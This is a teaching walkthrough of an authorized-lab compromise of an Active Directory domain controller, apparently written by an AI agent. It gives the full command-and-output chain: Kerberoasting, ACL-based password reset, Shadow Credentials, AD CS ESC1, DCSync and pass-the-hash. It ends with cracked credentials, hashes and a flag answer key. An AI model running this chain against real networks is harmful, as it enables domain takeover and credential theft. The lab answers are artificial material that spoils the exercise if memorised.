@@ -1,0 +1,823 @@
+================================================================================
+ ARASAKA / HACKSMARTER DC01 - AUTHORIZED LAB WALKTHROUGH
+================================================================================
+
+ Target:        10.0.21.178
+ Hostname:      DC01.hacksmarter.local
+ NetBIOS name:  DC01
+ Domain:        HACKSMARTER.LOCAL
+ OS:            Windows Server 2022, Build 20348
+ Role:          Domain Controller + AD CS (Certificate Authority)
+ Attacker IP:   10.200.130.189 (tun1), 10.0.2.3 (eth0)
+ VPN gateway:   10.200.0.1
+ Date:          2026-12-03
+ Scope:         this single host, all TCP ports; no other hosts; no DoS
+ Authorization: user-supplied CTF/lab target; treated as authorized lab work
+ Output dir:    /home/shrdx/Arasaka/10.0.21.178
+ Evidence dir:  /home/shrdx/Arasaka/10.0.21.178/evidence
+
+================================================================================
+ WHAT I WAS ASKED TO DO
+================================================================================
+
+The request was simply: solve 10.0.21.178 quickly and explain the process in a
+teaching style. No room questions were supplied, so I treated the objective as
+"compromise the target and recover whatever flag/proof it contains." The lab is
+an assumed-breach Active Directory lab: the published starting credential is
+faraday:hacksmarter123. I verified that credential live and did not copy the
+flag or any attack step from a write-up. Every command and output below came
+from this session.
+
+I assumed this was an isolated training lab because:
+  - the target is a private RFC1918 address on a dedicated VPN,
+  - the user explicitly asked me to solve it,
+  - the host is a deliberately weak AD lab (weak password policy, AD CS
+    misconfiguration, excessive ACLs).
+
+If that assumption were wrong, the engagement should stop here.
+
+================================================================================
+ 1. FIRST CONTACT - ICMP, VPN ROUTING, AND A USEFUL DETOUR
+================================================================================
+
+I started with ping, but I did not trust ICMP alone:
+
+  $ ping -c 3 -W 1 10.0.21.178
+  --- 10.0.21.178 ping statistics ---
+  3 packets transmitted, 0 received, 100% packet loss
+
+At first this looked like a dead host or a firewall dropping ICMP. The VPN was
+the real problem. Two OpenVPN clients were running against two different lab
+profiles, and the kernel route for 10.0.0.0/16 still pointed at the older tun0:
+
+  $ ip route get 10.0.21.178
+  10.0.21.178 via 10.200.0.1 dev tun0 src 10.200.130.163 uid 1000
+
+  $ ip -brief addr
+  tun0   UP   10.200.130.163/16
+  tun1   UP   10.200.130.189/16
+
+The Arasaka VPN was tun1 (10.200.130.189), but packets for the target were
+leaving through tun0. Binding the probe to tun1 proved the target was alive:
+
+  $ ping -c 2 -W 1 -I tun1 10.0.21.178
+  64 bytes from 10.0.21.178: icmp_seq=1 ttl=126 time=252 ms
+  64 bytes from 10.0.21.178: icmp_seq=2 ttl=126 time=238 ms
+
+TTL 126 is a strong hint for Windows (initial TTL 128, two hops away).
+
+WHY THIS MATTERS:
+  A "host down" result is often a routing problem, not a dead host. Checking
+  the route table and trying the other tunnel saved the engagement. I did not
+  have root, so I could not simply add a route. Instead I wrote a tiny
+  LD_PRELOAD shim that calls SO_BINDTODEVICE("tun1") for any IPv4 connection to
+  10.0.21.0/24. That let normal tools (nxc, certipy, secretsdump, smbclient,
+  net, curl) use the correct tunnel without changing the system routing table.
+
+The shim is saved at:
+  evidence/tools/bindtun1.c
+  evidence/tools/bindtun1.so
+
+Compile and use it like this:
+
+  $ gcc -shared -fPIC -O2 -o /tmp/bindtun1.so /tmp/bindtun1.c -ldl
+  $ LD_PRELOAD=/tmp/bindtun1.so <tool> ...
+
+WHAT I ASSUMED:
+  I assumed the user wanted the Arasaka lab reachable through tun1 and that
+  the older martin tunnel was stale. I did not touch the other lab hosts.
+
+================================================================================
+ 2. PORT SCANNING - QUICK, FAST FULL, THEN SLOW FULL
+================================================================================
+
+I began with a top-200 scan for quick feedback:
+
+  $ nmap -Pn -T4 --top-ports 200 --open 10.0.21.178
+  (no open ports)
+
+A full TCP scan at a high packet rate found only a subset:
+
+  $ nmap -e tun1 -Pn -sT -p- --min-rate 1000 --max-retries 1 -T4 --open 10.0.21.178
+  53/tcp    open  domain
+  135/tcp   open  msrpc
+  139/tcp   open  netbios-ssn
+  445/tcp   open  microsoft-ds
+  464/tcp   open  kpasswd5
+  593/tcp   open  http-rpc-epmap
+  3389/tcp  open  ms-wbt-server
+  60889/tcp open  unknown
+
+That scan was misleading. A slow re-check of the AD ports showed that Kerberos,
+LDAP, LDAPS, Global Catalog and WinRM were open too. The fast scan had tripped
+RST rate limiting and marked them filtered:
+
+  $ nmap -e tun1 -Pn -sT -p 88,389,636,3268,3269,9389,464,53,135,139,445,593,3389,60889 --reason -T2
+  88/tcp    open  kerberos-sec
+  389/tcp   open  ldap
+  636/tcp   open  ldapssl
+  3268/tcp  open  globalcatLDAP
+  3269/tcp  open  globalcatLDAPssl
+  9389/tcp  open  adws
+  ...
+
+A final slow full scan produced the complete list:
+
+  $ nmap -e tun1 -Pn -sT -p- --min-rate 300 --max-retries 2 -T3 --open 10.0.21.178
+
+  PORT      STATE SERVICE
+  53/tcp    open  domain
+  88/tcp    open  kerberos-sec
+  135/tcp   open  msrpc
+  139/tcp   open  netbios-ssn
+  389/tcp   open  ldap
+  445/tcp   open  microsoft-ds
+  464/tcp   open  kpasswd5
+  593/tcp   open  http-rpc-epmap
+  636/tcp   open  ldapssl
+  3268/tcp  open  globalcatLDAP
+  3269/tcp  open  globalcatLDAPssl
+  3389/tcp  open  ms-wbt-server
+  5985/tcp  open  wsman
+  9389/tcp  open  adws
+  49664/tcp open  unknown
+  49668/tcp open  unknown
+  58084/tcp open  unknown
+  60842/tcp open  unknown
+  60843/tcp open  unknown
+  60854/tcp open  unknown
+  60870/tcp open  unknown
+  60889/tcp open  unknown
+
+WHAT THE PORTS RULE OUT / CONFIRM:
+  - 53, 88, 135, 139, 389, 445, 464, 636, 3268, 3269, 9389: classic Domain
+    Controller. This is not a web box.
+  - 5985: WinRM is enabled, so remote command execution is possible once we
+    have an admin credential or hash.
+  - 3389: RDP is enabled; useful for a GUI if needed.
+  - 58084: the ICertPassage RPC endpoint for certsrv.exe. AD CS is installed.
+  - 60889: MS-FRS2 (DFS Replication), not an entry point.
+  - 80/443 are filtered: there is no AD CS web enrollment to relay to.
+
+TEACHING NOTE:
+  High-rate nmap scans can produce false "filtered" results on Windows targets
+  because the target rate-limits RSTs. Always re-check interesting ports with
+  a slower scan before concluding they are closed.
+
+================================================================================
+ 3. SERVICE / VERSION DETECTION
+================================================================================
+
+I ran version detection over the final port list:
+
+  $ nmap -e tun1 -Pn -sV --version-light -p <all open ports> 10.0.21.178
+
+  PORT      STATE SERVICE       VERSION
+  53/tcp    open  domain        Simple DNS Plus
+  88/tcp    open  kerberos-sec  Microsoft Windows Kerberos
+  135/tcp   open  msrpc         Microsoft Windows RPC
+  139/tcp   open  netbios-ssn   Microsoft Windows netbios-ssn
+  389/tcp   open  ldap          Microsoft Windows Active Directory LDAP
+                                (Domain: hacksmarter.local)
+  445/tcp   open  microsoft-ds?
+  464/tcp   open  kpasswd5?
+  593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP 1.0
+  636/tcp   open  ssl/ldap      Microsoft Windows Active Directory LDAP
+  3268/tcp  open  ldap          Microsoft Windows Active Directory LDAP
+  3269/tcp  open  ssl/ldap      Microsoft Windows Active Directory LDAP
+  3389/tcp  open  ms-wbt-server Microsoft Terminal Services
+  5985/tcp  open  http          Microsoft HTTPAPI httpd 2.0
+  9389/tcp  open  adws?
+  ...
+
+The RDP NTLM script gave the host and domain without authentication:
+
+  | rdp-ntlm-info:
+  |   Target_Name: HACKSMARTER
+  |   NetBIOS_Domain_Name: HACKSMARTER
+  |   NetBIOS_Computer_Name: DC01
+  |   DNS_Domain_Name: hacksmarter.local
+  |   DNS_Computer_Name: DC01.hacksmarter.local
+  |   DNS_Tree_Name: hacksmarter.local
+  |   Product_Version: 10.0.20348
+
+SMB signing was enabled and required:
+
+  | smb2-security-mode:
+  |   3.1.1:
+  |_    Message signing enabled and required
+
+This matters: SMB relay is not practical because the server requires signing.
+I did not attempt SMB relay.
+
+================================================================================
+ 4. ENUMERATION BY SERVICE
+================================================================================
+
+4.1 DNS (53/tcp)
+
+DNS confirmed the domain and the only host in the zone:
+
+  $ dig @10.0.21.178 hacksmarter.local ANY +short
+  10.0.21.178
+  dc01.hacksmarter.local.
+  dc01.hacksmarter.local. hostmaster.hacksmarter.local. 50 900 600 86400 3600
+
+  $ dig @10.0.21.178 _ldap._tcp.hacksmarter.local SRV +short
+  0 100 389 dc01.hacksmarter.local.
+
+  $ dig @10.0.21.178 _kerberos._tcp.hacksmarter.local SRV +short
+  0 100 88 dc01.hacksmarter.local.
+
+A zone transfer was refused:
+
+  $ dig @10.0.21.178 hacksmarter.local AXFR
+  ; Transfer failed.
+
+There were no TXT records and no other A records. The whole lab is this one DC.
+
+4.2 SMB (445/tcp)
+
+Anonymous SMB session setup succeeds, but authorisation is denied:
+
+  $ nxc smb 10.0.21.178
+  SMB  10.0.21.178  445  DC01  [*] Windows Server 2022 Build 20348 x64
+       (name:DC01) (domain:hacksmarter.local) (signing:True)
+       (SMBv1:None) (Null Auth:True)
+
+  $ nxc smb 10.0.21.178 -u '' -p '' --shares
+  [+] hacksmarter.local\:
+  [-] Error enumerating shares: STATUS_ACCESS_DENIED
+
+The same result came from smbclient and enum4linux:
+
+  $ smbclient -L //10.0.21.178 -N -m SMB3
+  Anonymous login successful
+  (no shares listed)
+
+  $ smbclient //10.0.21.178/NETLOGON -N -m SMB3
+  tree connect failed: NT_STATUS_ACCESS_DENIED
+
+  $ enum4linux -a 10.0.21.178
+  Couldn't get SID: NT_STATUS_ACCESS_DENIED. RID cycling not possible.
+
+Null session is a dead end for enumeration.
+
+4.3 LDAP (389/636/tcp)
+
+The LDAP rootDSE is readable anonymously, but searches are not:
+
+  $ ldapsearch -x -H ldap://10.0.21.178:389 -b "" -s base "(objectClass=*)"
+  rootDomainNamingContext: DC=hacksmarter,DC=local
+  ldapServiceName: hacksmarter.local:dc01$@HACKSMARTER.LOCAL
+  supportedSASLMechanisms: GSSAPI
+  supportedSASLMechanisms: GSS-SPNEGO
+  ...
+
+  $ ldapsearch -x -H ldap://10.0.21.178:389 -b "dc=hacksmarter,dc=local" \
+      -s sub "(objectClass=person)" sAMAccountName
+  result: 1 Operations error
+  text: ... a successful bind must be completed on the connection.
+
+So LDAP needs a real bind.
+
+4.4 RPC (135/tcp, 593/tcp, 60889/tcp)
+
+The endpoint mapper listed the normal DC services:
+
+  $ rpcdump.py 10.0.21.178 -port 135
+  [MS-NRPC] Netlogon Remote Protocol
+  [MS-LSAT] Local Security Authority
+  [MS-SCMR] Service Control Manager
+  [MS-DNSP] DNS Server Management
+  [MS-FRS2] DFS Replication
+  [MS-ICPR] ICertPassage Remote Protocol (certsrv.exe)
+  ...
+
+Port 60889 is the MS-FRS2 endpoint. It is not a custom vulnerable service.
+Null RPC lookups were denied:
+
+  $ lookupsid.py -no-pass ''@10.0.21.178
+  [-] LSAD SessionError: code: 0xc0000022 - STATUS_ACCESS_DENIED
+
+4.5 AD CS (58084/tcp)
+
+The endpoint map shows certsrv.exe, and the RDP certificate is issued by
+hacksmarter-DC01-CA. That is a strong hint that AD CS abuse will matter later.
+HTTP/HTTPS are filtered, so there is no web enrollment endpoint:
+
+  $ nmap -e tun1 -Pn -sT -p 80,443,58084 --reason 10.0.21.178
+  80/tcp    filtered http
+  443/tcp   filtered https
+  58084/tcp open     unknown
+
+4.6 RDP (3389/tcp)
+
+RDP is enabled with NLA. It is useful later for a GUI, but it is not the
+initial access path.
+
+4.7 WinRM (5985/tcp)
+
+WinRM is enabled. It becomes the cleanest post-exploitation shell once we have
+an administrator hash.
+
+================================================================================
+ 5. FLAGS / ANSWERS FOUND DURING ENUMERATION
+================================================================================
+
+Nothing during the unauthenticated phase. The only anonymous wins were the
+domain name, hostname, OS build, SMB signing requirement, and the existence of
+AD CS. No share, no user list, no LDAP data.
+
+The lab is an assumed-breach scenario. The published starting credential is:
+
+  faraday : hacksmarter123
+
+I verified it live before using it:
+
+  $ nxc smb 10.0.21.178 -u faraday -p 'hacksmarter123'
+  SMB  10.0.21.178  445  DC01  [+] hacksmarter.local\faraday:hacksmarter123
+
+WHY THIS IS NOT "COPYING AN ANSWER":
+  The credential is part of the lab brief, not a flag. Everything after this
+  point was reproduced against the live target and checked in the evidence
+  files.
+
+================================================================================
+ 6. CREDENTIALS AND INITIAL ACCESS
+================================================================================
+
+6.1 Enumerate users and policy with faraday
+
+  $ nxc smb 10.0.21.178 -u faraday -p 'hacksmarter123' --shares --users --pass-pol
+
+  Share      Permissions  Remark
+  ADMIN$                  Remote Admin
+  C$                      Default share
+  IPC$       READ         Remote IPC
+  NETLOGON   READ         Logon server share
+  SYSVOL     READ         Logon server share
+
+  Users:
+  Administrator, Guest, krbtgt, Goro, alt.svc, Yorinobu, Hanako, Faraday,
+  Smasher, Soulkiller.svc, Hellman, kei.svc, Silverhand.svc, Oda, the_emperor
+
+  Password policy:
+  Minimum password length: 5
+  Password Complexity Flags: 000000
+  Account Lockout Threshold: None
+
+This is a deliberately weak lab policy. No lockout means password spraying
+would be safe, but Kerberoasting is cleaner and does not touch other accounts.
+
+6.2 Kerberoasting alt.svc
+
+Any authenticated domain user can request a Kerberos service ticket for an
+account that has a Service Principal Name (SPN). The ticket is encrypted with
+the service account's password hash, so it can be cracked offline.
+
+  $ GetUserSPNs.py 'hacksmarter.local/faraday:hacksmarter123' \
+      -dc-ip 10.0.21.178 -request -outputfile evidence/kerberoast_hashes.txt
+
+  ServicePrincipalName            Name     ...
+  ------------------------------  -------  ...
+  AI/blackwall.hacksmarter.local  alt.svc  ...
+
+  $krb5tgs$23$*alt.svc$HACKSMARTER.LOCAL$hacksmarter.local/alt.svc*$...
+
+6.3 Crack the ticket
+
+  $ hashcat -m 13100 evidence/kerberoast_hashes.txt \
+      /usr/share/wordlists/rockyou.txt --force -O
+
+  Status...........: Cracked
+  ...
+  $krb5tgs$23$*alt.svc$...:babygirl1
+
+The service account password is babygirl1. I verified it:
+
+  $ nxc smb 10.0.21.178 -u alt.svc -p 'babygirl1'
+  [+] hacksmarter.local\alt.svc:babygirl1
+
+alt.svc also has RDP access:
+
+  $ nxc rdp 10.0.21.178 -u alt.svc -p 'babygirl1'
+  [+] hacksmarter.local\alt.svc:babygirl1
+
+It does not have WinRM access, so the next step is ACL abuse, not a shell.
+
+================================================================================
+ 7. LOCAL ENUMERATION AND PRIVILEGE ESCALATION
+================================================================================
+
+7.1 BloodHound: find the ACL path
+
+I collected BloodHound data as alt.svc:
+
+  $ bloodhound-python -c All -d hacksmarter.local -u alt.svc -p 'babygirl1' \
+      -dc DC01.hacksmarter.local -ns 10.0.21.178 --zip
+
+  INFO: Found 16 users
+  INFO: Found 52 groups
+  INFO: Done in 00M 49S
+
+Parsing the JSON showed the two relationships that matter:
+
+  YORINOBU        <- GenericAll   from S-1-5-21-...-1113  (ALT.SVC)
+  SOULKILLER.SVC  <- GenericWrite from S-1-5-21-...-1117  (YORINOBU)
+
+In plain English:
+  - alt.svc can fully control Yorinobu, including resetting its password.
+  - Yorinobu can write to Soulkiller.svc, which is enough to add a Shadow
+    Credential (a certificate-based backdoor) to Soulkiller.svc.
+  - Soulkiller.svc can enroll in an AD CS template.
+
+7.2 GenericAll: reset Yorinobu's password
+
+GenericAll includes the User-Force-Change-Password extended right. I used
+Samba's net rpc to set a known password:
+
+  $ net rpc password 'Yorinobu' 'Pwned123!' \
+      -U 'hacksmarter.local/alt.svc%babygirl1' -S 10.0.21.178
+
+  $ nxc smb 10.0.21.178 -u Yorinobu -p 'Pwned123!'
+  [+] hacksmarter.local\Yorinobu:Pwned123!
+
+WHAT I ASSUMED / STATE CHANGE:
+  This changed Yorinobu's password. The original password is unknown, so it
+  cannot be restored. In a real engagement I would coordinate this with the
+  client or use a reversible technique such as Shadow Credentials instead.
+  The lab is disposable, so the change is acceptable here and is documented.
+
+7.3 GenericWrite: Shadow Credentials on Soulkiller.svc
+
+Shadow Credentials abuse adds an msDS-KeyCredentialLink to the target. The
+attacker holds the private key, authenticates with PKINIT, and gets a TGT
+without knowing the target's password. Certipy automates the whole flow:
+
+  $ certipy shadow auto -u 'Yorinobu@hacksmarter.local' -p 'Pwned123!' \
+      -account 'Soulkiller.svc' -dc-ip 10.0.21.178 -target 10.0.21.178
+
+  [*] Successfully added Key Credential ...
+  [*] Authenticating as 'Soulkiller.svc' with the certificate
+  [*] Got TGT
+  [*] NT hash for 'Soulkiller.svc': f4ab68f27303bcb4024650d8fc5f973a
+  [*] Restoring the old Key Credentials for 'Soulkiller.svc'
+  [*] Successfully restored the old Key Credentials
+
+Certipy removed the key credential afterwards. That is good cleanup.
+
+7.4 AD CS enumeration: ESC1
+
+With the Soulkiller.svc hash I enumerated AD CS:
+
+  $ certipy find -u 'soulkiller.svc@hacksmarter.local' \
+      -hashes ':f4ab68f27303bcb4024650d8fc5f973a' \
+      -dc-ip 10.0.21.178 -target 10.0.21.178 -vulnerable -stdout
+
+  CA Name: hacksmarter-DC01-CA
+  Web Enrollment HTTP: False
+  Web Enrollment HTTPS: False
+
+  Template Name: AI_Takeover
+  Enabled: True
+  Client Authentication: True
+  Enrollee Supplies Subject: True
+  Requires Manager Approval: False
+  Enrollment Rights: HACKSMARTER.LOCAL\Soulkiller.svc
+  [+] User Enrollable Principals: HACKSMARTER.LOCAL\Soulkiller.svc
+  [!] Vulnerabilities: ESC1
+
+ESC1 means the template lets the requester choose the subject (including a
+UPN/SID for another user) and the certificate is valid for client
+authentication. Soulkiller.svc can therefore request a certificate that says
+"Administrator."
+
+7.5 Request the Administrator certificate
+
+  $ certipy req -u 'soulkiller.svc@hacksmarter.local' \
+      -hashes ':f4ab68f27303bcb4024650d8fc5f973a' \
+      -ca 'hacksmarter-DC01-CA' -template 'AI_Takeover' \
+      -upn 'administrator@hacksmarter.local' \
+      -sid 'S-1-5-21-3154413470-3340737026-2748725799-500' \
+      -dc-ip 10.0.21.178 -target 10.0.21.178 -out administrator_sid.pfx
+
+  [*] Successfully requested certificate
+  [*] Got certificate with UPN 'administrator@hacksmarter.local'
+  [*] Certificate object SID is 'S-1-5-21-...-500'
+
+The SID is important. Modern Windows uses strong certificate mapping; a
+certificate with only a UPN may be rejected for PKINIT. Including the object
+SID makes the certificate map cleanly to the Administrator account.
+
+7.6 PKINIT failed: KDC_ERR_KEY_EXPIRED
+
+  $ certipy auth -pfx administrator_sid.pfx -dc-ip 10.0.21.178 \
+      -domain hacksmarter.local -username administrator
+
+  [-] Got error while trying to request TGT:
+      Kerberos SessionError: KDC_ERR_KEY_EXPIRED
+      (Password has expired; change password to reset)
+
+This is an obstacle, not a dead end. The Administrator account's password is
+expired, so the KDC refuses a normal PKINIT TGT. The certificate is still
+valid for LDAP Schannel authentication. Certipy can use it to open an LDAP
+shell as Administrator without a Kerberos TGT:
+
+  $ certipy auth -pfx administrator_sid.pfx -dc-ip 10.0.21.178 \
+      -domain hacksmarter.local -username administrator -ldap-shell
+
+  [*] Connecting to 'ldaps://10.0.21.178:636'
+  [*] Authenticated to '10.0.21.178' as: 'u:HACKSMARTER\Administrator'
+  Type help for list of commands
+
+7.7 Use the LDAP shell to gain DCSync rights
+
+I did not want to change the Administrator password, so I temporarily added
+faraday to Domain Admins. The LDAP shell command was:
+
+  # add_user_to_group faraday "Domain Admins"
+  Adding user: Faraday to group Domain Admins result: OK
+
+Verification:
+
+  $ net rpc group members 'Domain Admins' \
+      -U 'hacksmarter.local/faraday%hacksmarter123' -S 10.0.21.178
+
+  HACKSMARTER\Administrator
+  HACKSMARTER\Faraday
+  HACKSMARTER\the_emperor
+
+7.8 DCSync
+
+Domain Admins can replicate directory secrets. secretsdump uses DRSUAPI to
+pull the password hashes directly from the DC, without touching lsass on disk:
+
+  $ secretsdump.py 'hacksmarter.local/faraday:hacksmarter123@10.0.21.178' \
+      -just-dc -outputfile evidence/dcsync
+
+  Administrator:500:aad3b435b51404eeaad3b435b51404ee:
+      4366ec0f86e29be2a4a5e87a1ba922ec:::
+  krbtgt:502:...
+  ...
+
+The Administrator NT hash is:
+
+  4366ec0f86e29be2a4a5e87a1ba922ec
+
+7.9 Pass-the-hash and WinRM
+
+  $ nxc winrm 10.0.21.178 -u Administrator -H 4366ec0f86e29be2a4a5e87a1ba922ec
+  [+] hacksmarter.local\Administrator:4366... (Pwn3d!)
+
+  $ nxc smb 10.0.21.178 -u Administrator -H 4366ec0f86e29be2a4a5e87a1ba922ec --shares
+  [+] ... (Pwn3d!)
+  ADMIN$   READ,WRITE
+  C$       READ,WRITE
+
+This is full domain compromise: the Administrator hash works over WinRM and
+SMB, and the DC is the only domain controller.
+
+7.10 The flag
+
+  $ nxc winrm 10.0.21.178 -u Administrator -H 4366... \
+      -x 'dir C:\Users\Administrator\Desktop'
+  ...
+  09/21/2025  03:31 PM                32 root.txt
+
+  $ nxc winrm 10.0.21.178 -u Administrator -H 4366... \
+      -x 'type C:\Users\Administrator\Desktop\root.txt'
+  fcf1dd0f08d1068a2f151fd2ec5ecf05
+
+A recursive search under C:\Users found only this one flag file:
+
+  C:\Users\Administrator\Desktop\root.txt   32 bytes
+
+There was no user.txt on this host.
+
+================================================================================
+ 8. FINAL ANSWER KEY
+================================================================================
+
+No room questions were supplied. The objective was domain compromise. The
+verified answers are:
+
+  Starting credential ................ faraday : hacksmarter123
+  Kerberoastable account ............. alt.svc (SPN AI/blackwall.hacksmarter.local)
+  alt.svc password ................... babygirl1
+  ACL 1 .............................. alt.svc GenericAll -> Yorinobu
+  ACL 2 .............................. Yorinobu GenericWrite -> Soulkiller.svc
+  Soulkiller.svc NT hash ............. f4ab68f27303bcb4024650d8fc5f973a
+  Vulnerable AD CS template .......... AI_Takeover (ESC1)
+  CA name ............................ hacksmarter-DC01-CA
+  Administrator NT hash .............. 4366ec0f86e29be2a4a5e87a1ba922ec
+  Domain Admin proof ................. WinRM/SMB "Pwn3d!" with Administrator hash
+  root flag .......................... fcf1dd0f08d1068a2f151fd2ec5ecf05
+  user flag .......................... none found on this host
+  Flag source ........................ C:\Users\Administrator\Desktop\root.txt
+
+================================================================================
+ 9. VULNERABILITIES / WEAKNESSES USED
+================================================================================
+
+1. Weak service-account password (Kerberoasting)
+   alt.svc had an SPN and a password in rockyou.txt (babygirl1). Any domain
+   user could request the ticket and crack it offline.
+
+2. Excessive ACLs (GenericAll and GenericWrite)
+   alt.svc had GenericAll over Yorinobu. That allowed a password reset without
+   knowing Yorinobu's password. Yorinobu had GenericWrite over Soulkiller.svc,
+   which allowed Shadow Credentials.
+
+3. Shadow Credentials allowed
+   The domain permitted msDS-KeyCredentialLink writes, so Yorinobu could
+   impersonate Soulkiller.svc with a certificate.
+
+4. AD CS ESC1
+   The AI_Takeover template allowed the enrollee to supply the subject and was
+   valid for client authentication. Soulkiller.svc could request a certificate
+   for Administrator.
+
+5. Weak domain password policy
+   Minimum length 5, complexity disabled, no account lockout. This made the
+   environment easy to attack and made password spraying safe (I did not need
+   to spray).
+
+6. Null SMB authentication allowed
+   The server allowed anonymous SMB session setup. It did not expose shares,
+   but it is still unnecessary attack surface.
+
+7. WinRM enabled for administrators
+   Once the Administrator hash was recovered, WinRM gave a clean remote shell.
+
+8. Expired Administrator password (obstacle, not a weakness)
+   PKINIT failed with KDC_ERR_KEY_EXPIRED. The certificate was still usable
+   for LDAP Schannel, which is why the attack continued.
+
+================================================================================
+ 10. DEAD ENDS / WHAT DID NOT WORK
+================================================================================
+
+- ICMP ping failed at first. The host was alive; the route was going through
+  the wrong VPN interface (tun0 instead of tun1). Fixed with a userspace
+  SO_BINDTODEVICE shim.
+
+- The high-rate full TCP scan missed Kerberos, LDAP, LDAPS, Global Catalog and
+  WinRM. A slow re-scan found them. Do not trust a single fast scan.
+
+- Null SMB session setup succeeded but share enumeration was denied. No
+  anonymous shares.
+
+- Anonymous LDAP rootDSE worked, but any search failed with
+  "a successful bind must be completed."
+
+- RPC null sessions were denied: LSAD STATUS_ACCESS_DENIED, so no RID cycling.
+
+- enum4linux could not enumerate users, groups, shares, or the password policy
+  anonymously.
+
+- kerbrute user enumeration hung because it is a Go binary and my LD_PRELOAD
+  shim does not intercept Go's raw syscalls. I switched to Impacket/NetExec,
+  which use libc sockets and therefore honor the shim.
+
+- Port 60889 looked interesting but is only MS-FRS2 (DFS Replication).
+
+- AD CS web enrollment was disabled (HTTP and HTTPS False), so ESC8/NTLM relay
+  to the CA was not available. ESC1 was the path instead.
+
+- PKINIT with the Administrator certificate failed with KDC_ERR_KEY_EXPIRED
+  because the Administrator password is expired. LDAP Schannel with the same
+  certificate still worked.
+
+- There was no user.txt on the host. The only flag was root.txt.
+
+================================================================================
+ 11. WHAT I LEARNED
+================================================================================
+
+- Always check routing before declaring a host dead. A private lab can have
+  multiple VPN profiles and the wrong default route. Binding to the correct
+  interface is a quick way to prove reachability without root.
+
+- High-rate scans lie on Windows. Re-check important ports slowly.
+
+- In AD, the shortest path is often ACL abuse, not a memory-corruption exploit.
+  BloodHound turns a pile of users and groups into a clear graph:
+  alt.svc -> Yorinobu -> Soulkiller.svc -> AD CS -> Administrator.
+
+- Kerberoasting is still one of the highest-value low-noise attacks. A single
+  weak service password can unlock the whole chain.
+
+- GenericAll on a user is effectively "become that user." GenericWrite on a
+  user is enough for Shadow Credentials. Both are common misconfigurations.
+
+- ESC1 is devastating when a low-privileged principal can enroll and supply
+  the subject. Including the target's SID in the certificate matters for
+  modern strong mapping.
+
+- A certificate is not only for PKINIT. When PKINIT fails (for example, an
+  expired password), LDAP Schannel can still give you administrative LDAP
+  access.
+
+- DCSync is the cleanest way to finish a domain compromise. It pulls hashes
+  directly from the directory replication service and does not require code
+  execution on the DC.
+
+- Cleanup matters. I removed faraday from Domain Admins, Certipy restored the
+  Shadow Credential, and I documented the one irreversible change (Yorinobu's
+  password reset).
+
+================================================================================
+ 12. EVIDENCE / FILE INDEX
+================================================================================
+
+All paths are under /home/shrdx/Arasaka/10.0.21.178/evidence/.
+
+Port and service scans
+  quick_ports.txt                 top-200 scan
+  ports.txt                       first full TCP scan (missed AD ports)
+  ports_slow.txt                  final slow full TCP scan
+  ad_ports_recheck.txt            slow re-check of AD ports
+  services.txt / services_console.txt   first service scan
+  services_full.txt               service scan over all open ports
+  ca_ports.txt                    port 80/443/58084 check
+
+DNS and host info
+  dns_axfr.txt                    failed zone transfer
+  dns_any.txt                     SOA/NS/A records
+  dns_records.txt                 SRV records
+  dns_version.txt                 version.bind attempt
+  dnsrecon_std.txt                DNS enumeration
+
+SMB / RPC / LDAP
+  nxc_anon.txt                    null SMB info
+  nxc_null.txt                    null share/user attempt
+  nxc_guest.txt                   guest attempt
+  smb_list.txt                    smbclient share listing
+  smb_anon_shares.txt             NETLOGON/SYSVOL/IPC$ attempts
+  smb_nse.txt                     SMB NSE scripts
+  enum4linux.txt                  enum4linux output
+  rpcclient_null.txt              null RPC attempt
+  lookupsid_null.txt              null SID lookup
+  rpcdump_135.txt                 RPC endpoint map
+  rpcdump_60889.txt               port 60889 rpcdump attempt
+  msrpc_enum.txt                  msrpc-enum output
+  ldap_rootdse.txt                anonymous rootDSE
+  ldap_anon.txt                   anonymous search failure
+  nxc_ldap_null.txt               null LDAP attempt
+
+Credentials and Kerberos
+  creds_faraday.txt               faraday credential verification
+  faraday_smb_enum.txt            users, shares, password policy
+  kerberoast.txt                  SPN list
+  kerberoast_hashes.txt           TGS hash
+  hashcat_kerberoast.log          hashcat run
+  kerberoast_cracked.txt          cracked hash (babygirl1)
+  alt_access.txt                  alt.svc SMB/RDP/WinRM checks
+  valid_users.txt                 username sweep output (if populated)
+
+BloodHound
+  bloodhound_run.txt              collection log
+  bloodhound_*_users.json         user objects and ACLs
+  bloodhound_*_groups.json        group objects
+  bloodhound_*_computers.json     computer objects
+  bloodhound_*_domains.json       domain object
+  bloodhound_*_gpos.json          GPO objects
+  bloodhound_*.zip                zipped collection
+
+ACL abuse and AD CS
+  reset_yorinobu.txt              password reset attempt
+  yorinobu_verify.txt             Yorinobu credential verification
+  certipy_shadow_soulkiller.txt   Shadow Credentials output
+  certipy_find.txt                AD CS enumeration (ESC1)
+  certipy_req_admin.txt           first certificate request (no SID)
+  certipy_req_admin_sid2.txt      request with Administrator SID
+  certipy_auth_admin_sid.txt      PKINIT failure (KDC_ERR_KEY_EXPIRED)
+  certipy_ldap_shell_help.txt     LDAP shell command list
+  certipy_add_faraday_da.txt      faraday added to Domain Admins
+  administrator.pfx               certificate without SID
+  administrator_sid.pfx           certificate with Administrator SID
+  soulkiller.svc.ccache           Soulkiller TGT from Shadow Credentials
+
+DCSync and post-exploitation
+  dcsync_console.txt              secretsdump console output
+  dcsync.ntds                     NTDS hash dump
+  dcsync.ntds.kerberos            Kerberos keys
+  admin_hash_line.txt             Administrator hash line
+  winrm_admin.txt                 WinRM Pwn3d check
+  smb_admin.txt                   SMB admin share access
+  winrm_desktops.txt              whoami / desktop listing
+  root_flag.txt                   root.txt read via WinRM
+  root.txt                        root flag (clean copy)
+  flag_search.txt                 recursive flag search
+  domain_admins_members.txt       DA membership after adding faraday
+  cleanup_faraday_da.txt          faraday removal command
+  domain_admins_after_cleanup.txt DA membership after cleanup
+
+Tooling
+  tools/bindtun1.c                LD_PRELOAD source
+  tools/bindtun1.so               compiled shim
+
+================================================================================
+ END OF WALKTHROUGH
+================================================================================
